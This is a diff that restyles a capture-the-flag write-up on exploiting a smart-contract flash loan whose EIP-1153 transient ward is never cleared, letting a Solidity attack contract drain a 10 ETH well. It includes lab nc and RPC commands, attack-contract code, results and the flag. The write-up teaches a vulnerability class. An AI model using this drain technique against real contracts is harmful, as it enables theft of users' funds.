@@ -4,19 +4,13 @@
 - **Target:** `nc 10.240.9.80 31337`, RPC `http://10.240.9.80:8545`
 - **Flag:** `MCTF26{tr4ns13nt_w4rds_l1ng3r_d17ba4}`
 
-## Summary
+The Setup contract considers the challenge solved when the Mana Well balance is zero. The Well has a flash loan that makes you a transient ward for the callback (EIP-1153 `TSTORE`/`TLOAD`) and then checks `balance >= oldBalance + fee`. The bug: it never clears that transient ward when the flash loan returns. Since `withdraw()` skips balance deduction for the active ward, I could flash-loan with zero fee, keep the ward, and drain the well in the same transaction.
 
-The Setup contract marks the challenge solved when the Mana Well balance is zero. The Well offers a flash loan that grants the caller a **transient ward** (EIP-1153 `TSTORE`/`TLOAD`) for the duration of the callback, then checks that `balance >= oldBalance + fee`. However, it never clears the transient ward after the flash loan returns. `withdraw()` skips balance deduction when `msg.sender` is the active ward, so in the same transaction we can flash-loan with zero fee, let the ward persist, and withdraw the entire well balance.
-
-## Recon / commands run
-
-### Instance info
+## Asking the instance for details
 
 ```bash
 printf 'info\n' | nc -w 5 10.240.9.80 31337
 ```
-
-Output:
 
 ```text
 id: Setup
@@ -26,7 +20,9 @@ contract: 0xD509309c6ee274F1470927C24aF897f6D5D3dCA1
 deployer: 0x5b5f3a8CF038Ec88416B614cB8677Be29E61c99e
 ```
 
-### On-chain inspection
+## Reading the contracts off-chain
+
+I hit the RPC directly for the Setup contract:
 
 ```python
 python3 - <<'PY'
@@ -41,11 +37,9 @@ print('balance', rpc_call('eth_getBalance',[addr,'latest'])['result'])
 PY
 ```
 
-Setup contract selectors/behavior (from bytecode):
-- `isSolved()` = `0x64d98f6e` → returns `balance(well) == 0`
-- `well()` = `0xc0878f0c` → returns `0x3b718aa640cdae7a3672002b491b898885545af2`
+From the bytecode I pulled the selectors: `isSolved()` = `0x64d98f6e` → returns `balance(well) == 0`, and `well()` = `0xc0878f0c` → returns `0x3b718aa640cdae7a3672002b491b898885545af2`.
 
-### Well inspection
+Then the Well itself:
 
 ```python
 python3 - <<'PY'
@@ -59,8 +53,6 @@ code=c('eth_getCode',[well,'latest'])
 print('code_len', len(code))
 PY
 ```
-
-Output:
 
 ```text
 bal 0x8ac7230489e80000   # 10 ETH
@@ -79,9 +71,7 @@ curl -sS "https://www.4byte.directory/api/v1/signatures/?hex_signature=0xbf333f2
 
 Also present: `withdraw(uint256)` `0x2e1a7d4d`, `balanceOf(address)` `0x70a08231`, `deposit()` `0xd0e30db0`.
 
-## Vulnerability
-
-Key observations from disassembly/trace:
+## What the bytecode told me
 
 - `flashLoan(uint256,bytes)`:
   - requires transient ward slot 0 is zero (`TLOAD`), else reverts `A ward is already active`
@@ -96,13 +86,11 @@ Key observations from disassembly/trace:
   - sends ETH to `msg.sender`
 - `deposit()` / receive: deposit requires no active ward; plain receive accepts ETH without crediting balance.
 
-Because transient storage persists for the entire transaction, after `flashLoan` returns the caller is still ward and can `withdraw` the full well balance with no accounting deduction.
+Transient storage lives for the whole transaction, so after `flashLoan` returns the caller is still ward and can `withdraw` the full well balance with no accounting deduction.
 
-## Exploit
+## The attack contract
 
-The attack must be done from a contract (not constructor-only, because flashLoan requires callback target extcodesize > 0; also callback happens during constructor before code is deployed).
-
-### Attack contract
+This had to be done from a contract, not constructor-only — `flashLoan` requires the callback target's `extcodesize > 0`, and the callback happens during the constructor before code is deployed.
 
 ```solidity
 // SPDX-License-Identifier: MIT
@@ -126,7 +114,7 @@ contract Attack {
 }
 ```
 
-### Compile, deploy, attack
+## Deploying and calling it
 
 Compiled with `py-solc-x` (solc 0.8.28), deployed/called with web3.py:
 
@@ -137,8 +125,6 @@ acct=Account.create()
 # deploy Attack(well), then call attack()
 ```
 
-Observed result:
-
 ```text
 deploy 1
 attack 1
@@ -146,14 +132,18 @@ well bal 0
 solved True
 ```
 
-### Flag
+Then the flag:
 
 ```bash
 printf 'flag\n' | nc -w 5 10.240.9.80 31337
 ```
 
-Output:
-
 ```text
 | MCTF26{tr4ns13nt_w4rds_l1ng3r_d17ba4} |
 ```
+
+## What I took from it
+
+- EIP-1153 transient storage persists until the transaction ends, so a ward that isn't cleared stays useful after the flash loan callback returns.
+- The ward privilege in `withdraw()` skipped `balances` accounting entirely — that was the drain primitive.
+- The whole thing needed a deployed contract because of the `EXTCODESIZE` callback check; an EOA couldn't have done it.
